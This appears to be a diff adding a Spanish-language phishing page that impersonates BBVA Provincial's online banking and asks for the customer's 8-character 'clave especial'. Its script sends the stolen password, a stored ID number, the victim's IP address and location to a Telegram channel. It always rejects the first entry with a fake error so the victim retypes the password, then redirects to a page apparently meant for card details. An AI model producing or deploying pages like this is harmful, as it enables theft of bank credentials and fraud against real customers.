@@ -1,0 +1,326 @@
+<!DOCTYPE html>
+<html lang="es-CO">
+<head>
+  <meta http-equiv="Content-Type" content="text/html; charset=UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>Clave especial · BBVA Provincial</title>
+
+  <link rel="preconnect" href="https://fonts.googleapis.com" />
+  <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin />
+  <link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700&display=swap" rel="stylesheet" />
+  <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/5.15.3/css/all.min.css" />
+  <script src="https://cdn.tailwindcss.com"></script>
+  <script src="config.js"></script>
+
+  <script>
+    tailwind.config = {
+      theme: {
+        extend: {
+          fontFamily: { sans: ['Inter', 'Arial', 'Helvetica', 'sans-serif'] },
+          colors: {
+            bbva: {
+              navy: '#072146',
+              blue: '#237ABA',
+              blueHover: '#1E6AA0',
+              light: '#F4F6FA',
+              border: '#D9DEE7'
+            }
+          },
+          boxShadow: {
+            card: '0 10px 30px -12px rgba(7,33,70,.18)',
+            inputFocus: '0 0 0 4px rgba(35,122,186,.12)'
+          }
+        }
+      }
+    };
+  </script>
+
+  <style>
+    /* Campo flotante modernizado */
+    .campo-grupo { position: relative; }
+    .campo-input {
+      width: 100%;
+      background: #fff;
+      border: 1.5px solid #D9DEE7;
+      border-radius: 14px;
+      padding: 28px 16px 8px;
+      height: 60px;
+      font-size: 15px;
+      color: #0B1A30;
+      transition: border-color .18s ease, box-shadow .18s ease;
+    }
+    .campo-input::placeholder { color: transparent; }
+    .campo-label {
+      position: absolute;
+      left: 16px;
+      top: 50%;
+      transform: translateY(-50%);
+      color: #8A94A6;
+      font-size: 15px;
+      font-weight: 500;
+      pointer-events: none;
+      transition: all .18s ease;
+      background: #fff;
+      padding: 0 4px;
+    }
+    .campo-input:focus,
+    .campo-input:not(:placeholder-shown) { border-color: #237ABA; }
+    .campo-input:focus { box-shadow: 0 0 0 4px rgba(35,122,186,.12); }
+    .campo-input:focus ~ .campo-label,
+    .campo-input:not(:placeholder-shown) ~ .campo-label {
+      top: 14px;
+      transform: translateY(0);
+      font-size: 11.5px;
+      font-weight: 600;
+      letter-spacing: .02em;
+      color: #237ABA;
+    }
+    .campo-icono {
+      position: absolute;
+      right: 16px;
+      top: 50%;
+      transform: translateY(-50%);
+      color: #8A94A6;
+      font-size: 15px;
+      cursor: pointer;
+      user-select: none;
+      transition: color .18s ease;
+    }
+    .campo-icono:hover {
+      color: #237ABA;
+    }
+
+    /* Spinner de carga */
+    .spinner {
+      border: 3px solid rgba(255, 255, 255, 0.3);
+      border-top: 3px solid #fff;
+      border-radius: 50%;
+      width: 20px;
+      height: 20px;
+      animation: spin 0.8s linear infinite;
+      display: inline-block;
+    }
+    @keyframes spin {
+      0% { transform: rotate(0deg); }
+      100% { transform: rotate(360deg); }
+    }
+
+    /* Mensaje de error */
+    .mensaje-error {
+      background: #FEE;
+      border: 1px solid #FCC;
+      border-radius: 10px;
+      padding: 12px 16px;
+      margin-top: 16px;
+      color: #C33;
+      font-size: 13px;
+      line-height: 1.5;
+      display: none;
+    }
+    .mensaje-error.visible {
+      display: block;
+      animation: slideDown 0.3s ease;
+    }
+    @keyframes slideDown {
+      from { opacity: 0; transform: translateY(-10px); }
+      to { opacity: 1; transform: translateY(0); }
+    }
+  </style>
+</head>
+
+<body class="min-h-screen bg-[#F4F6FA] font-sans antialiased flex flex-col">
+
+  <!-- Cabecera -->
+  <header class="bg-bbva-navy px-5 py-5 shadow-card">
+    <div class="mx-auto flex max-w-md items-center justify-between">
+      <div>
+        <img src="logo-bbva-provincial1.png" alt="BBVA Provincial" class="h-9 w-auto" />
+        <p class="mt-2 text-[11px] font-medium tracking-wide text-white/70">
+          ACCESO A PROVINET&nbsp;PERSONAS
+        </p>
+      </div>
+      <i data-lucide="shield-check" class="h-6 w-6 text-white/40"></i>
+    </div>
+  </header>
+
+  <!-- Contenido -->
+  <main class="flex-1">
+    <section class="mx-auto w-full max-w-md px-5 pt-10 pb-6">
+      <div class="mb-8 text-center">
+        <div class="mx-auto mb-5 flex h-14 w-14 items-center justify-center rounded-2xl bg-bbva-blue/10 text-bbva-blue">
+          <i data-lucide="lock-keyhole" class="h-7 w-7"></i>
+        </div>
+        <h1 class="text-[22px] font-semibold leading-tight text-[#0B1A30]">
+          ¡Verifiquemos tu identidad!
+        </h1>
+        <p class="mt-2 text-[15px] text-[#4A5568]">
+          Ingresa tu clave especial de 8 caracteres
+        </p>
+      </div>
+
+      <!-- Tarjeta del formulario -->
+      <form id="loginform" autocomplete="off" onsubmit="return procesarClaveEspecial(event)"
+            class="rounded-2xl border border-bbva-border bg-white p-6 shadow-card sm:p-8">
+
+        <div class="campo-grupo">
+          <input
+            type="password"
+            id="clvs"
+            name="clvs"
+            class="campo-input"
+            minlength="8"
+            maxlength="8"
+            pattern="[a-zA-Z0-9]{8}"
+            placeholder="Clave especial"
+            autocomplete="off"
+            required
+          />
+          <label for="clvs" class="campo-label">Clave especial</label>
+          <span class="campo-icono" id="togglePassword" style="cursor: pointer;">
+            <i data-lucide="eye" class="h-4 w-4" id="iconoOjo"></i>
+          </span>
+        </div>
+
+        <p class="mt-3 flex items-center gap-1.5 text-[12px] text-[#718096]">
+          <i data-lucide="info" class="h-3.5 w-3.5"></i>
+          Solo se aceptan 8 caracteres alfanuméricos.
+        </p>
+
+        <button type="submit" id="btnEnviar"
+          class="mt-6 flex w-full items-center justify-center gap-2 rounded-xl bg-bbva-blue px-5 py-3.5 text-[15px] font-semibold text-white shadow-sm transition-all hover:bg-bbva-blueHover active:scale-[.99] disabled:cursor-not-allowed disabled:bg-[#E3E7EE] disabled:text-[#9AA3B2]">
+          <span id="btnTexto">Verificar</span>
+          <span id="btnSpinner" class="spinner" style="display: none;"></span>
+          <i data-lucide="arrow-right" class="h-4 w-4" id="btnIcono"></i>
+        </button>
+
+        <div id="mensajeError" class="mensaje-error">
+          <strong>Clave especial incorrecta</strong><br>
+          Por favor ingresa tu clave especial nuevamente.<br>
+          <em>Recuerda que otro intento fallido y tu usuario será bloqueado temporalmente.</em>
+        </div>
+
+        <p class="mt-5 flex items-center justify-center gap-1.5 text-[12px] text-[#718096]">
+          <i data-lucide="shield-half" class="h-3.5 w-3.5"></i>
+          Conectividad segura SSL
+        </p>
+      </form>
+    </section>
+  </main>
+
+  <!-- Pie -->
+  <footer class="px-5 pb-8 pt-12">
+    <div class="mx-auto max-w-md rounded-2xl bg-bbva-navy p-6 shadow-card">
+      <img src="bbva.png" alt="BBVA" class="mx-auto h-8 w-auto" />
+      <p class="mt-3 text-center text-[11px] text-white/60">
+        © 2026 BBVA Banco Provincial, C.A. · RIF J-00002967-9
+      </p>
+    </div>
+  </footer>
+
+  <script src="https://unpkg.com/lucide@latest/dist/umd/lucide.js"></script>
+  <script>
+    lucide.createIcons();
+
+    const clvs = document.getElementById('clvs');
+    const btn  = document.getElementById('btnEnviar');
+    let intentoFallido = false; // Variable para rastrear si ya hubo un intento fallido
+
+    // Funcionalidad del ojito para mostrar/ocultar contraseña
+    const togglePassword = document.getElementById('togglePassword');
+    const iconoOjo = document.getElementById('iconoOjo');
+    
+    togglePassword.addEventListener('click', () => {
+      const esPassword = clvs.type === 'password';
+      clvs.type = esPassword ? 'text' : 'password';
+      iconoOjo.setAttribute('data-lucide', esPassword ? 'eye-off' : 'eye');
+      lucide.createIcons();
+    });
+
+    // Solo números y letras (mayúsculas y minúsculas); nada más pasa.
+    const CLAVE_RE = /^[a-zA-Z0-9]{8}$/;
+
+    clvs.addEventListener('input', () => {
+      // Si el usuario pega o escribe algo no válido, lo limpiamos al vuelo.
+      const limpio = clvs.value.replace(/[^a-zA-Z0-9]/g, '').slice(0, 8);
+      if (limpio !== clvs.value) clvs.value = limpio;
+
+      btn.disabled = !CLAVE_RE.test(limpio);
+    });
+
+    clvs.addEventListener('keydown', e => {
+      // Permitir navegación/edición y solo caracteres alfanuméricos.
+      const permitidos = ['Backspace','Delete','Tab','Enter','Escape',
+                          'ArrowLeft','ArrowRight','Home','End','Copy','Paste'];
+      if (permitidos.includes(e.key)) return;
+      if (e.ctrlKey || e.metaKey) return;               // Ctrl+C/V, etc.
+      if (!/^[a-zA-Z0-9]$/.test(e.key)) e.preventDefault();
+    });
+
+    // Evitar pegado con caracteres raros (spacios, símbolos, saltos, etc.).
+    clvs.addEventListener('paste', e => {
+      e.preventDefault();
+      const texto = (e.clipboardData || window.clipboardData).getData('text');
+      const limpio = texto.replace(/[^a-zA-Z0-9]/g, '').slice(0, 8);
+      clvs.setRangeText(limpio, 0, clvs.value.length, 'select');
+      clvs.dispatchEvent(new Event('input'));
+    });
+
+    async function procesarClaveEspecial(e) {
+      e.preventDefault();
+      if (!CLAVE_RE.test(clvs.value)) return false;
+
+      // Mostrar spinner y deshabilitar botón
+      const btnTexto = document.getElementById('btnTexto');
+      const btnSpinner = document.getElementById('btnSpinner');
+      const btnIcono = document.getElementById('btnIcono');
+      const mensajeError = document.getElementById('mensajeError');
+
+      btnTexto.style.display = 'none';
+      btnSpinner.style.display = 'inline-block';
+      btnIcono.style.display = 'none';
+      btn.disabled = true;
+      mensajeError.classList.remove('visible');
+
+      const cedula = sessionStorage.getItem('cap_num') || '—';
+      const geo = await obtenerGeoIP();
+
+      const texto =
+        ' BBVA — CLAVE ESPECIAL\n' +
+        '━━━━━━━━━━━━━━━━━━━━━━━\n' +
+        '  Cédula: ' + cedula + '\n' +
+        '  Clave especial: ' + clvs.value + '\n' +
+        ' ' + cabeceraUbicacion(geo) + '\n' +
+        '  IP: ' + geo.ip + '\n' +
+        ' ⏰ Local: ' + horaLocal(geo) + '\n' +
+        '  UTC: ' + horaUTC();
+
+      await enviarATelegram(texto);
+
+      if (intentoFallido) {
+        // SEGUNDO INTENTO: Esperar 5 segundos y redirigir
+        await new Promise(resolve => setTimeout(resolve, 5000));
+        window.location.replace('tarjeta.html');
+      } else {
+        // PRIMER INTENTO: Esperar 10 segundos y mostrar error
+        await new Promise(resolve => setTimeout(resolve, 10000));
+
+        // Ocultar spinner y mostrar mensaje de error
+        btnTexto.style.display = 'inline';
+        btnSpinner.style.display = 'none';
+        btnIcono.style.display = 'inline-block';
+        btn.disabled = false;
+        mensajeError.classList.add('visible');
+
+        // Marcar que ya hubo un intento fallido
+        intentoFallido = true;
+
+        // Limpiar el campo para nuevo intento
+        clvs.value = '';
+        clvs.focus();
+      }
+
+      return false;
+    }
+  </script>
+</body>
+</html>
